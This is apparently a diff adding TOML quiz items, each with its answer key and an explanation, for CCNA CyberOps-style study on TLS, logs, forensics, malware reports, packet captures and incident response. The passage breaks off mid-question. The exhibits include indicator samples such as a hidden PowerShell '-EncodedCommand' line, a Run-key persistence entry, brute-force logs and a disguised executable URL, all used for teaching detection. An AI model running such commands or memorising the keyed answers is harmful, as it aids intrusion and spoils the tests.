+section = 2
+
+[[exams.questions]]
+q = "When a browser opens an HTTPS site, which of these never crosses the network?"
+right = ["The server's private key"]
+wrong = ["The server's public key", "The server's certificate", "A signature from the server"]
+why = "The server proves that it has the private key by signing something with it. The key itself stays put."
+
+[[exams.questions]]
+q = "Why does TLS use symmetric encryption for the data?"
+right = ["It's much faster"]
+wrong = ["It doesn't need a key", "Each side has a different key", "It's the only kind that can't be broken"]
+why = "Asymmetric methods prove who the server is and agree on a secret. Then the fast kind takes over."
+
+[[exams.questions]]
+q = "Match each part of this cipher suite to its job: `TLS_ECDHE_RSA_WITH_AES_128_GCM_SHA256`"
+targets = [
+    { name = "ECDHE", items = ["Agrees on a secret"] },
+    { name = "RSA", items = ["Proves who the server is"] },
+    { name = "AES_128_GCM", items = ["Encrypts the data"] },
+    { name = "SHA256", items = ["Hash for making keys"] },
+]
+why = "The order is key exchange, authentication, encryption and hash."
+
+[[exams.questions]]
+q = "What does this cipher suite tell you about the connection?"
+exhibit = '''
+TLS_AES_256_GCM_SHA384
+'''
+right = ["It uses TLS 1.3"]
+wrong = ["It uses RSA to exchange keys", "It isn't encrypted", "It uses SSL 3.0"]
+why = "TLS 1.3 names have only the encryption and the hash. TLS 1.2 names also list the key exchange."
+
+[[exams.questions]]
+q = "What's wrong with this certificate?"
+exhibit = '''
+subject=CN=shop.lab.example.com
+issuer=CN=shop.lab.example.com
+notBefore=Dec  1 00:00:00 2026 GMT
+notAfter=Nov 28 00:00:00 2037 GMT
+'''
+right = ["It's self-signed"]
+wrong = ["It has expired", "It has no public key", "It was issued by a well-known authority"]
+why = "The subject and the issuer are the same, so nobody else has checked it. The dates are fine for 2027."
+
+[[exams.questions]]
+q = "Which field does a browser compare with the site's name?"
+right = ["Subject alternative name"]
+wrong = ["Serial number", "Signature algorithm", "Issuer"]
+why = "It lists every name that the certificate covers."
+
+[[exams.questions]]
+q = "Someone emails you a `.p12` file with a certificate in it. Why should that worry you?"
+right = ["It probably has the private key in it too"]
+wrong = ["It can only be opened by a certificate authority", "It means the certificate has been revoked", "It's a kind of Windows program"]
+why = "PKCS #12 puts a certificate and its key in one file."
+
+[[exams.questions]]
+q = "Match each standard to what it's for."
+targets = [
+    { name = "PKCS #1", items = ["RSA"] },
+    { name = "PKCS #7", items = ["Signed or encrypted messages"] },
+    { name = "PKCS #10", items = ["A request for a certificate"] },
+    { name = "PKCS #12", items = ["A certificate and key in one file"] },
+]
+why = "Number 10 is the one that you send to a certificate authority."
+
+[[exams.questions]]
+q = "An attacker recorded a year of traffic, and has now stolen the server's private key. They still can't read any of it. Why?"
+right = ["The connections used ephemeral keys"]
+wrong = ["The certificate had expired", "The traffic was compressed", "The key was in a PKCS #8 file"]
+why = "Each connection had its own secret, which was thrown away. That's forward secrecy."
+
+[[exams.questions]]
+q = "A site has a valid certificate and a padlock. What does that prove?"
+right = ["The connection is encrypted, and the name matches"]
+wrong = ["The site is honest", "The site has no malware on it", "The company behind it has been inspected"]
+why = "Anyone can get a certificate for a name that they own, and that includes phishing sites."
+
+[[exams.questions]]
+q = "A computer sends hundreds of DNS queries, each with a long random name under one domain. What's likely?"
+right = ["Data is being tunneled in DNS"]
+wrong = ["The computer's clock is wrong", "The DNS server is offline", "The browser is checking a certificate"]
+why = "Attackers can hide data in the names they look up, and a firewall that lets DNS through lets that data out."
+
+[[exams.questions]]
+q = "A script holds a long string of Base64 that it decodes and runs. What's this called?"
+right = ["Obfuscation"]
+wrong = ["Encryption", "Tunneling", "Hashing"]
+why = "Base64 has no key, so anyone can decode it. It's there to get past people and simple searches."
+
+[[exams.questions]]
+q = "You can't decrypt some suspicious HTTPS traffic. What can you still use?"
+right = ["Timing, size and destination"]
+wrong = ["The URL's full path", "The form that was filled in", "The name of the user who logged in to the site"]
+why = "Those stay visible. The path, the form and the login are all inside the encryption."
+
+# ---------------------------------------------------------------- Test 8. Windows, Linux and server profiles
+
+[[exams]]
+id = "ccnacbr-profile"
+topic = "Operating systems and profiles"
+guide = "/blog/2026/ccna-cybersecurity-operating-systems/"
+section = 3
+
+[[exams.questions]]
+q = "Which registry root key holds settings for the whole computer?"
+right = ["HKEY_LOCAL_MACHINE"]
+wrong = ["HKEY_CURRENT_USER", "HKEY_CLASSES_ROOT", "HKEY_USERS"]
+why = "The current user's settings are in HKEY_CURRENT_USER. HKEY_CLASSES_ROOT says which program opens which file."
+
+[[exams.questions]]
+q = "Malware added a value under `...\\CurrentVersion\\Run`. What for?"
+right = ["To start again when someone logs in"]
+wrong = ["To delete the event log", "To raise its CVSS score", "To open a listening port"]
+why = "Programs listed there run at login. It's one of the first places to check."
+
+[[exams.questions]]
+q = "Match each Windows event ID to what happened."
+targets = [
+    { name = "4624", items = ["A login worked"] },
+    { name = "4625", items = ["A login failed"] },
+    { name = "4688", items = ["A process started"] },
+    { name = "1102", items = ["The security log was cleared"] },
+]
+why = "A cleared log is always worth a question, because somebody chose to do it."
+
+[[exams.questions]]
+q = "What happened here?"
+exhibit = '''
+02:11:04  4625  account=admin   source=198.51.100.99   (x 214)
+02:19:37  4624  account=admin   source=198.51.100.99   type=10
+02:21:02  4720  new account=helpdesk2
+02:21:09  4732  helpdesk2 added to Administrators
+'''
+right = ["Someone guessed a password and made a new administrator"]
+wrong = ["A user changed their own password", "The server was restarted and its services came back", "A service failed to start"]
+why = "4625 is a failed login, 4624 one that worked, 4720 a new account, and 4732 adding it to a group. Type 10 is Remote Desktop."
+
+[[exams.questions]]
+q = "How do threads differ from processes?"
+right = ["Threads in one process share its memory"]
+wrong = ["Each thread has its own registry", "A process always belongs to a thread", "Threads run only on Linux"]
+why = "A process has its own memory, and at least one thread doing the work."
+
+[[exams.questions]]
+q = "On Linux, what's true of an account called `support` that has the user ID 0?"
+right = ["It has root's full rights"]
+wrong = ["It can't log in", "It's an ordinary account with no home directory", "It can only read files"]
+why = "Linux looks at the number, not the name. There should be only one account with 0."
+
+[[exams.questions]]
+q = "Which permissions should a private key have?"
+right = ["`600`"]
+wrong = ["`644`", "`755`", "`777`"]
+why = "Only the owner can read and write it. With 644, everyone on the system could read it."
+
+[[exams.questions]]
+q = "Which parent and child would worry you most?"
+right = ["`winword.exe` starting `powershell.exe`"]
+wrong = ["`explorer.exe` starting `winword.exe`", "`services.exe` starting `svchost.exe`", "`explorer.exe` starting `chrome.exe`"]
+why = "A document has no good reason to start a shell. Explorer is the desktop, so it starts whatever a person clicks."
+
+[[exams.questions]]
+q = "What does an inode hold?"
+right = ["A file's owner, permissions and times"]
+wrong = ["A file's name", "A list of the running processes", "The password of the file's owner"]
+why = "The name is kept in the directory, which points to the inode."
+
+[[exams.questions]]
+section = 5
+q = "Which command shows the ports that a Linux server is listening on?"
+right = ["`ss -tlnp`"]
+wrong = ["`ps aux`", "`crontab -l`", "`ls -l /etc`"]
+why = "`-l` is for listening. `ps` shows processes, and `crontab -l` shows scheduled jobs."
+
+[[exams.questions]]
+section = 5
+q = "A server sends data out every five minutes, and the program isn't running in between. Which part of its profile should you check?"
+right = ["Scheduled tasks"]
+wrong = ["Listening ports", "Logged-in users", "Installed applications"]
+why = "Something starts it at regular times, such as cron or Task Scheduler."
+
+[[exams.questions]]
+section = 5
+q = "Match each finding to the part of a server's profile."
+targets = [
+    { name = "Listening ports", items = ["Something answers on 4444"] },
+    { name = "Running processes", items = ["A program is running from `/tmp`"] },
+    { name = "Service accounts", items = ["`backup` logged in from another country"] },
+    { name = "Applications", items = ["A file-sharing program was installed"] },
+]
+why = "A profile only helps if it was made before anything went wrong."
+
+# ---------------------------------------------------------------- Test 9. Logs, the 5-tuple and regular expressions
+
+[[exams]]
+id = "ccnacbr-logs"
+topic = "Logs and the 5-tuple"
+guide = "/blog/2026/ccna-cybersecurity-logs/"
+section = 4
+
+[[exams.questions]]
+section = 1
+q = "Which five values are the 5-tuple?"
+right = ["Two addresses, two ports and the protocol"]
+wrong = ["Two MAC addresses, two addresses and the time", "The user, the computer, the app, the port and the time", "Two addresses, the VLAN, the URL and the protocol"]
+why = "They identify one connection, so you can find it in more than one log."
+
+[[exams.questions]]
+section = 1
+q = "An alert from outside the firewall names 203.0.113.10, port 51522, at 09:14:05. Which computer was it?"
+exhibit = '''
+08:51:20 Built outbound TCP for outside:203.0.113.20/443 to inside:10.20.30.22/51522 (203.0.113.10/51522)
+09:14:05 Built outbound TCP for outside:198.51.100.23/8080 to inside:10.20.30.31/51522 (203.0.113.10/51522)
+'''
+right = ["10.20.30.31"]
+wrong = ["10.20.30.22", "203.0.113.20", "198.51.100.23"]
+why = "The port appears twice, so the time and destination decide. 10.20.30.22 used the same port 23 minutes earlier."
+
+[[exams.questions]]
+section = 1
+q = "You've traced an attack to 10.20.30.31. What should you check before you name the computer?"
+right = ["Which one had that address at the time"]
+wrong = ["Whether the address is even or odd", "How many bytes it sent yesterday", "Which address it has right now"]
+why = "DHCP moves addresses between computers. Its log says who had it, and when."
+
+[[exams.questions]]
+q = "Match each line to the tool that wrote it."
+targets = [
+    { name = "Firewall", items = ["Deny tcp src outside:192.0.2.50/40123 dst inside:10.0.0.8/3389"] },
+    { name = "Proxy", items = ["GET http://news.example/a.html 200 Mozilla/5.0"] },
+    { name = "Antivirus", items = ["C:\\Temp\\a.exe quarantined"] },
+    { name = "NetFlow", items = ["10.0.0.5 51000 10.0.0.8 443 TCP 12 packets 4100 bytes"] },
+]
+why = "Look for what only one of them would know: a translation or rule, a URL, a file's path, or only totals."
+
+[[exams.questions]]
+q = "Which tool wrote this?"
+exhibit = '''
+priority=1 sid=1000771 msg="Exploit attempt in SMB" src=10.0.0.5:50122 dst=10.0.0.8:445 action=blocked
+'''
+right = ["An IPS"]
+wrong = ["NetFlow", "A proxy", "DHCP"]
+why = "It has a signature number, a priority and a judgement about what the traffic is."
+
+[[exams.questions]]
+q = "A log line says `app=BitTorrent port=443 action=deny`. Which tool is it from?"
+right = ["Network application control"]
+wrong = ["A packet filter on a router", "NetFlow", "An antivirus on the computer"]
+why = "Port 443 is usually the web. Only something that recognises apps would know better."
+
+[[exams.questions]]
+q = "Which of these does `10\\.20\\.30\\.[0-9]+` match?"
+right = ["`10.20.30.7`"]
+wrong = ["`10x20x30x7`", "`10.20.30.`", "`10.20.31.7`"]
+why = "`\\.` is a real full stop, and `[0-9]+` needs at least one digit."
+
+[[exams.questions]]
+q = "Which pattern matches both `error` and `errors`, and nothing longer?"
+right = ["`^errors?$`"]
+wrong = ["`^error+$`", "`^error.*$`", "`^[errors]$`"]
+why = "`?` makes the `s` optional, and `^` and `$` hold both ends. `+` would repeat the last `r`."
+
+[[exams.questions]]
+q = "What does `[^0-9]` match?"
+right = ["One character that isn't a digit"]
+wrong = ["A digit at the start of a line", "Any number of digits", "A `^` and then a digit"]
+why = "Inside the brackets, a `^` at the start means not. Outside them, it means the start of the line."
+
+[[exams.questions]]
+section = 3
+q = "What happened on this server?"
+exhibit = '''
+09:11:48 sshd: Failed password for backup from 198.51.100.99 port 41266
+09:11:51 sshd: Failed password for admin from 198.51.100.99 port 41273
+09:11:54 sshd: Failed password for root from 198.51.100.99 port 41280
+09:11:57 sshd: Accepted password for backup from 198.51.100.99 port 41288
+'''
+right = ["`backup` logged in after its password was guessed"]
+wrong = ["An administrator reset the password for `backup`", "The backup job failed", "The address was blocked after three tries"]
+why = "Three failures in nine seconds, on three accounts, all come from one address. Then that address gets in."
+
+[[exams.questions]]
+section = 3
+q = "What should you make of this command line?"
+exhibit = '''
+powershell.exe -WindowStyle Hidden -EncodedCommand SQBFAFgA
+'''
+right = ["Somebody wanted the command hidden"]
+wrong = ["It's how Windows normally starts", "PowerShell is being updated", "The user typed a command by hand"]
+why = "It hides the window, and the command itself is encoded."
+
+[[exams.questions]]
+section = 3
+q = "Two logs disagree about which event came first. What should you check?"
+right = ["The time zone and the clock on each device"]
+wrong = ["The size of each log", "The names of the two files", "How many users each device has"]
+why = "Logs can be in different time zones, and a device without NTP drifts."
+
+[[exams.questions]]
+section = 3
+q = "A line says `playbook=isolate-host action=quarantine-vlan result=success ticket=INC-88`. Where is it from?"
+right = ["A SOAR platform"]
+wrong = ["A DHCP server", "NetFlow", "A web server"]
+why = "It says what was done about an alert, by a playbook, and links it to a ticket."
+
+# ---------------------------------------------------------------- Test 10. Evidence and attribution
+
+[[exams]]
+id = "ccnacbr-evidence"
+topic = "Evidence and attribution"
+guide = "/blog/2026/ccna-cybersecurity-evidence/"
+section = 3
+
+[[exams.questions]]
+q = "Match each kind of evidence to an example."
+targets = [
+    { name = "Best evidence", items = ["An exact image of the disk, with a matching hash"] },
+    { name = "Corroborative", items = ["A second log that agrees with the first"] },
+    { name = "Indirect", items = ["The person's badge was used nearby at the time"] },
+]
+why = "Best evidence is the thing itself. Corroborative evidence supports it. Indirect evidence needs you to draw a conclusion."
+
+[[exams.questions]]
+q = "A server's log shows that a file was copied at 02:14. The firewall's log shows a large transfer from that server at 02:14. What's the firewall's log?"
+right = ["Corroborative evidence"]
+wrong = ["Best evidence", "A chain of custody", "An indicator of attack"]
+why = "It comes from another system, and supports what you already have."
+
+[[exams.questions]]
+q = "Which one is an indicator of attack, and not of compromise?"
+right = ["A document starts PowerShell, which reads another process's memory"]
+wrong = ["The SHA-256 hash of a known malware file", "An IP address that's on a blocklist", "A registry key that one kind of malware makes"]
+why = "It's behaviour that shows what someone's trying to do. The others are things that were left behind."
+
+[[exams.questions]]
+q = "What does a chain of custody record?"
+right = ["Who held the evidence, when, and what they did"]
+wrong = ["Which computers the malware spread to", "The order in which the logs were written", "Who had access to the network"]
+why = "Without it, someone could say that the evidence was changed along the way."
+
+[[exams.questions]]
+q = "Why should you be careful about naming the threat actor?"
+right = ["Addresses and tools can be borrowed or faked"]
+wrong = ["It's against the law to name one", "Threat actors never use the same tool twice", "Only the firewall can do it"]
+why = "Someone can use another country's servers, or another group's malware."
+
+[[exams.questions]]
+q = "In attribution, what are assets?"
+right = ["The things that were attacked, and why they matter"]
+wrong = ["The tools that the attacker used", "The analysts working on the case", "The money that the attacker asked for"]
+why = "Knowing what was attacked can help to show who would want it."
+
+[[exams.questions]]
+q = "Which is the strongest evidence that a person was in the building?"
+right = ["The original camera recording of them walking in"]
+wrong = ["The door's record of their badge", "Their computer being turned on that morning", "An email that says they'd be in"]
+why = "It shows the person. A badge record shows only that the badge was there, so it's indirect."
+
+[[exams.questions]]
+section = 5
+q = "Using the order in NIST SP 800-86, which should you collect first from a running computer?"
+right = ["Network connections"]
+wrong = ["The contents of the disk", "Running processes", "The backup from last week"]
+why = "They change the fastest. The disk isn't volatile, so it comes after all of the volatile data."
+
+[[exams.questions]]
+section = 5
+q = "Malware is running on a laptop. Why not turn it off straight away?"
+right = ["What's in its memory would be lost"]
+wrong = ["The disk would be erased", "The laptop's MAC address would change", "Its hash would no longer match"]
+why = "Memory can hold keys, connections and programs that never touch the disk. Take it off the network, then collect."
+
+[[exams.questions]]
+section = 5
+q = "You make an image of a disk, and its hash doesn't match the original's. What does that mean?"
+right = ["The two aren't the same, so don't rely on the image"]
+wrong = ["The image is fine, because every copy has its own hash", "An attacker changed the original", "The disk is encrypted"]
+why = "An exact copy has the same hash. Find out why, and make another."
+
+[[exams.questions]]
+section = 5
+q = "What does a write blocker do?"
+right = ["Lets you read a disk without changing it"]
+wrong = ["Stops malware from writing to memory", "Encrypts the evidence", "Blocks a user from saving files"]
+why = "Just plugging a disk in can change it, so a blocker stops every write."
+
+# ---------------------------------------------------------------- Test 11. Malware reports
+
+[[exams]]
+id = "ccnacbr-malware"
+topic = "Malware reports"
+guide = "/blog/2026/ccna-cybersecurity-malware-reports/"
+section = 3
+
+[[exams.questions]]
+q = "What's this file?"
+exhibit = '''
+$ xxd holiday.jpg | head -1
+00000000: 4d5a 9000 0300 0000 0400 0000 ffff 0000  MZ..............
+'''
+right = ["A Windows program"]
+wrong = ["A JPEG picture", "A PDF", "A text file"]
+why = "`4D5A`, or `MZ`, starts a Windows program. Its name says picture, but a name can say anything."
+
+[[exams.questions]]
+q = "A sandbox says that a file did nothing. What should you conclude?"
+right = ["It might have noticed the sandbox, so keep looking"]
+wrong = ["The file is safe, so it can be opened", "The sandbox is broken, and needs a restart", "The file is only a picture"]
+why = "Some malware waits, or checks where it's running. A clean report isn't proof."
+
+[[exams.questions]]
+q = "What did the program do here?"
+exhibit = '''
+"registry": [
+  { "action": "set",
+    "key": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+    "name": "Updater", "data": "C:\\ProgramData\\upd.exe" }
+]
+'''
+right = ["Made sure that it starts at each login"]
+wrong = ["Deleted the user's account", "Opened a port on the firewall", "Turned off logging"]
+why = "Programs named in a `Run` key start when the user logs in."
+
+[[exams.questions]]
+q = "Match each part of a report to what you'd do with it."
+targets = [
+    { name = "SHA-256 hash", items = ["Search every computer for the same file"] },
+    { name = "Domain name", items = ["Search the proxy and DNS logs"] },
+    { name = "Process tree", items = ["Look for the same chain of programs starting"] },
+]
+extra = ["Order a new laptop"]
+why = "A report is most useful when it becomes a search."
+
+[[exams.questions]]
+q = "In a file's report, what do the MD5 and SHA-256 values do?"
+right = ["Identify the file"]
+wrong = ["Say how dangerous it is", "Say who wrote it", "Decrypt it"]
+why = "They're fingerprints. The score is what says how dangerous the sandbox thinks it is."
+
+[[exams.questions]]
+q = "Firewall Management Center gives a file a threat score of 82. What does that mean?"
+right = ["It's rated very high"]
+wrong = ["It's rated low", "82 computers have the file", "It was found 82 days ago"]
+why = "The scale goes from 0 to 100, and 76 and over is very high."
+
+[[exams.questions]]
+q = "A process opens another one, sets aside memory in it, writes to it, and starts a thread there. What do those API calls suggest?"
+right = ["Code is being put inside another program"]
+wrong = ["A file is being printed", "The computer is shutting down", "A user is changing their password"]
+why = "It's called process injection. Each call can be normal on its own, and the order gives it away."
+
+[[exams.questions]]
+section = 4
+q = "In this alert, which side is the server?"
+exhibit = '''
+src=10.0.0.5:50122 dst=10.0.0.8:445 proto=tcp
+'''
+right = ["10.0.0.8"]
+wrong = ["10.0.0.5", "Both", "Neither"]
+why = "445 is the well-known port for Windows file sharing. 50122 is a high port that the client picked."
+
+[[exams.questions]]
+section = 4
+q = "You block malware by its hash. The next day it's back. What's the likely reason?"
+right = ["The attacker changed the file a little"]
+wrong = ["Hashes stop working after 24 hours", "The hash was written in capitals", "The file was renamed"]
+why = "One changed byte gives a new hash. A new name doesn't, because the hash is only about the contents."
+
+[[exams.questions]]
+section = 4
+q = "Which clue is hardest for an attacker to change?"
+right = ["How they work"]
+wrong = ["A file's hash", "An IP address", "A domain name"]
+why = "New files, addresses and names are cheap. New habits and tools take time."
+
+[[exams.questions]]
+section = 4
+q = "Which URL deserves the closest look?"
+right = ["`http://203.0.113.66/invoice.pdf.exe`"]
+wrong = ["`https://docs.example.com/guide`", "`https://www.example.com/images/logo.png`", "`https://intranet.example.com/timesheet`"]
+why = "It has an address in place of a name, no encryption, and a program that's dressed up as a PDF."
+
+[[exams.questions]]
+section = 4
+q = "An alert names a process, its path and its parent. Which one looks wrong?"
+right = ["`C:\\Users\\kim\\AppData\\Local\\Temp\\svchost.exe`"]
+wrong = ["`C:\\Windows\\System32\\svchost.exe`", "`C:\\Windows\\explorer.exe`", "`C:\\Program Files\\Editor\\editor.exe`"]
+why = "The real `svchost.exe` is in `System32`. A copy in a temporary folder is borrowing its name."
+
+# ---------------------------------------------------------------- Test 12. Packet headers
+
+[[exams]]
+id = "ccnacbr-headers"
+topic = "Packet headers"
+guide = "/blog/2026/ccna-cybersecurity-packet-headers/"
+section = 4
+
+[[exams.questions]]
+q = "What does this show?"
+exhibit = '''
+09:02:20.700 IP 10.20.30.99.41873 > 10.20.40.80.21: Flags [S]
+09:02:20.701 IP 10.20.30.99.41873 > 10.20.40.80.22: Flags [S]
+09:02:20.702 IP 10.20.30.99.41873 > 10.20.40.80.23: Flags [S]
+09:02:20.703 IP 10.20.30.99.41873 > 10.20.40.80.25: Flags [S]
+'''
+right = ["A port scan"]
+wrong = ["A normal web visit", "A SYN flood on one port", "A DNS lookup"]
+why = "One address sends a SYN to a different port each time, and very fast."
+
+[[exams.questions]]
+q = "A scanner sends a SYN to port 22, and gets back a SYN-ACK. What does it learn?"
+right = ["The port is open"]
+wrong = ["The port is closed", "A firewall dropped the packet", "The computer is turned off"]
+why = "A closed port answers with RST. A dropped packet gets no answer at all."
+
+[[exams.questions]]
+q = "Match each IPv4 protocol number to its name."
+targets = [
+    { name = "1", items = ["ICMP"] },
+    { name = "6", items = ["TCP"] },
+    { name = "17", items = ["UDP"] },
+]
+extra = ["ARP"]
+why = "They're in the protocol field. IPv6's next header field uses 6 and 17 too, but ICMP for IPv6 is 58."
+
+[[exams.questions]]
+q = "Which field drops by one at each router?"
+right = ["Time to live"]
+wrong = ["Total length", "Protocol", "Fragment offset"]
+why = "When it gets to 0, the packet is dropped. IPv6 calls the same thing hop limit."
+
+[[exams.questions]]
+q = "Which IPv6 field does the job of IPv4's protocol field?"
+right = ["Next header"]
+wrong = ["Flow label", "Hop limit", "Traffic class"]
+why = "It says what comes next, such as TCP, or an extra IPv6 header."
+
+[[exams.questions]]
+q = "A packet arrives with the FIN, PSH and URG flags all set. What is it?"
+right = ["An Xmas scan"]
+wrong = ["The start of a normal connection", "A normal end to a connection", "A DNS reply"]
+why = "No ordinary program sends that. The answer can tell a scanner whether a port is closed."
+
+[[exams.questions]]
+q = "A computer sends many UDP packets and gets back ICMP type 3, code 3. What does that code mean?"
+right = ["The port is unreachable"]
+wrong = ["The time to live ran out", "The network has moved", "The ping worked"]
+why = "Nothing is listening on that UDP port. Many of these to one computer suggest a UDP scan."
+
+[[exams.questions]]
+q = "A capture from your office shows an attacker's packets from the internet. Whose MAC address is the source?"
+right = ["Your router's"]
+wrong = ["The attacker's", "Your internet provider's website's", "The attacker's router's"]
+why = "A MAC address only lasts for one hop. Each router puts in its own."
+
+[[exams.questions]]
+q = "An email says it's from support@lab.example.com. What does this capture tell you?"
+exhibit = '''
+MAIL FROM:<promo@prize-draw.example>
+250 OK
+...
+From: IT Support <support@lab.example.com>
+Subject: Your password ends today
+'''
+right = ["The envelope and the letter have different senders"]
+wrong = ["The email was encrypted before it was sent", "The email was written but never sent", "The server refused the sender"]
+why = "`MAIL FROM` is what the server was told. `From:` is what the reader sees. A mismatch is common in phishing, though mailing lists do it too."
+
+[[exams.questions]]
+q = "Match each protocol to its port."
+targets = [
+    { name = "SMTP", items = ["25"] },
+    { name = "POP3", items = ["110"] },
+    { name = "IMAP", items = ["143"] },
+    { name = "HTTPS", items = ["443"] },
+]
+extra = ["53"]
+why = "IMAP with TLS uses 993."
+
+[[exams.questions]]
+q = "Hundreds of DNS replies to one computer have the response code 3. What does that mean?"
+right = ["It's asking for names that don't exist"]
+wrong = ["Its DNS server is turned off", "It's asking for three names at once", "The replies are encrypted"]
+why = "Some malware tries a long list of made-up names until one of them works."
+
+[[exams.questions]]
+q = "What makes HTTP/2 harder to read in a capture than HTTP/1.1?"
+right = ["It uses binary frames, with several streams at once"]
+wrong = ["It has no status codes or headers", "It's carried in ICMP", "It uses a new connection for every picture"]
+why = "You need a tool that understands the frames. Browsers also use it only over TLS."
+
+[[exams.questions]]
+q = "What does this filter show?"
+exhibit = '''
+tcpdump -r a.pcap 'tcp[tcpflags] == tcp-syn'
+'''
+right = ["Packets with only the SYN flag"]
+wrong = ["Every TCP packet", "Packets with SYN and ACK", "Connections that have finished"]
+why = "`==` compares all the flags with SYN alone. Those are the first packets of connections, and scans."
+
+# ---------------------------------------------------------------- Test 13. Work out an attack from a capture
+
+[[exams]]
+id = "ccnacbr-pcap"
+topic = "Analysing a capture"
+guide = "/blog/2026/ccna-cybersecurity-pcap-analysis/"
+section = 4
+
+[[exams.questions]]
+q = "Match each outcome to its example."
+targets = [
+    { name = "True positive", items = ["An alert, and it was an attack"] },
+    { name = "False positive", items = ["An alert about a normal backup"] },
+    { name = "False negative", items = ["An attack that nobody was told about"] },
+    { name = "True negative", items = ["Normal traffic, and no alert"] },
+]
+why = "The second word says whether there was an alert. The first says whether that was right."
+
+[[exams.questions]]
+q = "Which outcome is the most dangerous?"
+right = ["False negative"]
+wrong = ["False positive", "True negative", "True positive"]
+why = "An attack is going on, and nobody knows."
+
+[[exams.questions]]
+q = "An alert says that someone's scanning your network. It's the tester that you hired. What do you call it?"
+right = ["Benign"]
+wrong = ["A false negative", "A true negative", "A false positive, because there was no scan"]
+why = "The alert was right about the scan. It just wasn't meant to do harm."
+
+[[exams.questions]]
+q = "What can deep packet inspection do that a stateful firewall can't?"
+right = ["Find an exploit inside an allowed connection"]
+wrong = ["Block a port number", "Remember which connections are open", "Allow replies to come back"]
+why = "It reads the contents. The stateful firewall sees a connection that it's meant to allow."
+
+[[exams.questions]]
+q = "Which one can drop an attack's packets before they arrive?"
+right = ["An IPS that's inline"]
+wrong = ["An IDS on a SPAN port", "A tap with a recorder on it", "A NetFlow collector"]
+why = "It's in the path, so it can drop packets. The others see a copy, or only totals. Some IDS sensors can send a TCP reset, but the packet has already gone past."
+
+[[exams.questions]]
+q = "Your IDS on a SPAN port misses some packets when the network is busy. Why?"
+right = ["The switch is copying more than the port can carry"]
+wrong = ["SPAN ports only copy every second packet", "The IDS is blocking them", "The packets are too small to copy"]
+why = "The switch drops copies that don't fit. A tap copies the cable directly, so it doesn't depend on the switch."
+
+[[exams.questions]]
+q = "You need to know who a server talked to eight months ago. Which source is most likely to help?"
+right = ["NetFlow records"]
+wrong = ["Full packet captures", "The server's memory", "The switch's MAC address table"]
+why = "They're small enough to keep for a long time. Full captures take far more space."
+
+[[exams.questions]]
+q = "Which Wireshark display filter shows only web requests that send data to a server?"
+right = ["`http.request.method == \"POST\"`"]
+wrong = ["`tcp port 80 and host 10.0.0.5`", "`ip.addr == 80`", "`http.response.code == 200`"]
+why = "The one with `tcp port 80` is written as a capture filter. A response comes from the server, not to it."
+
+[[exams.questions]]
+q = "How do you save a file that was downloaded over HTTP in a capture?"
+right = ["File, Export Objects, HTTP"]
+wrong = ["Statistics, Conversations", "Analyze, Expert Information", "Edit, Find Packet"]
+why = "Wireshark puts the pieces of the file back together from the TCP stream. Treat it as dangerous."
+
+[[exams.questions]]
+q = "The server said `Content-Type: image/jpeg`, and the exported file starts with `MZ`. What does that tell you?"
+right = ["It's a program that was sent as a picture"]
+wrong = ["It's a picture that was damaged on the way", "It's a picture from a newer camera", "Wireshark exported the wrong stream"]
+why = "The header is only what the server says. The first bytes show what it is."
+
+[[exams.questions]]
+q = "Which one is the source port of the client?"
+exhibit = '''
+15  41.754  10.20.30.15 → 203.0.113.66  TCP 66  50864 → 80 [SYN] Seq=0 Win=64240
+'''
+right = ["`50864`"]
+wrong = ["`80`", "`66`", "`203.0.113.66`"]
+why = "The client picks a high port for itself, and connects to the server's well-known one."
+
+[[exams.questions]]
+section = 1
+q = "Which change in a computer's traffic looks most like data loss?"
+right = ["40 GB going out at 3 am to an address that it's never used"]
+wrong = ["2 GB coming in from an update server in the morning", "Many short connections to the company's web server", "A slow video call in the afternoon"]
+why = "The direction, the time, the size and the new address all point the same way."
+
+[[exams.questions]]
+section = 5
+q = "Match each finding to the part of a network profile."
+targets = [
+    { name = "Total throughput", items = ["The link is three times as busy as usual"] },
+    { name = "Session duration", items = ["One connection has been open for nine days"] },
+    { name = "Ports used", items = ["Traffic on 4444 for the first time"] },
+    { name = "Critical asset address space", items = ["A guest laptop reaches the payroll servers"] },
+]
+why = "Each one needs a baseline to compare with."
+
+# ---------------------------------------------------------------- Test 14. Incident response
+
+[[exams]]
+id = "ccnacbr-response"
+topic = "Incident response"
+guide = "/blog/2026/ccna-cybersecurity-incident-response/"
+section = 5
+
+[[exams.questions]]
+q = "Match each job to its phase."
+targets = [
+    { name = "Preparation", items = ["Test the backups and train the team"] },
+    { name = "Detection and analysis", items = ["Work out which computers are affected"] },
+    { name = "Containment, eradication and recovery", items = ["Isolate the laptop and rebuild it"] },
+    { name = "Post-incident activity", items = ["Hold a meeting about what to do better"] },
+]
+why = "These are the four phases from NIST SP 800-61 revision 2, which the exam's topics use."
+
+[[exams.questions]]
+q = "You've confirmed that a laptop is infected, and it's still talking to the attacker. What comes next?"
+right = ["Take it off the network"]
+wrong = ["Restore it from a backup", "Write the final report", "Buy a new firewall"]
+why = "Contain first, so that it doesn't get worse. Then remove the malware, and only then recover."
+
+[[exams.questions]]
+q = "A server was restored from backup, and was infected again an hour later. Which step was missed?"
+right = ["Eradication"]
+wrong = ["Detection", "Preparation", "The final report"]
+why = "The weakness or the stolen account was still there. Remove the cause before you recover."
+
+[[exams.questions]]
+q = "Which of these belongs in an incident response plan?"
+right = ["Approval from senior management"]
+wrong = ["The exact commands to rebuild each server", "The names of known attackers", "A copy of last month's logs"]
+why = "NIST lists it, with the mission, goals, communication, metrics and a roadmap. Exact steps go in procedures."
+
+[[exams.questions]]
+q = "When does the lessons learned meeting take place?"
+right = ["In the post-incident phase"]
+wrong = ["During containment", "Before the plan is written", "While the alert is being checked"]
+why = "What comes out of it improves the preparation for next time."
+
+[[exams.questions]]
+q = "Which group should help to decide whether customers have to be told about stolen data?"
+right = ["Legal"]
+wrong = ["Physical security", "The help desk", "The network team"]
+why = "Laws and contracts say who has to be told, and how soon. Public affairs then helps with how to say it."
+
+[[exams.questions]]
+q = "Match each action to its step in the Cyber Kill Chain."
+targets = [
+    { name = "Reconnaissance", items = ["Collects names from the company's website"] },
+    { name = "Delivery", items = ["Sends an email with a document"] },
+    { name = "Installation", items = ["Adds a service that starts with the computer"] },
+    { name = "Actions on objectives", items = ["Copies the customer database"] },
+]
+why = "Exploitation comes between delivery and installation, when the document's code runs."
+
+[[exams.questions]]
+q = "An infected laptop connects to an outside server every minute to ask for orders. Which step in the Kill Chain is it?"
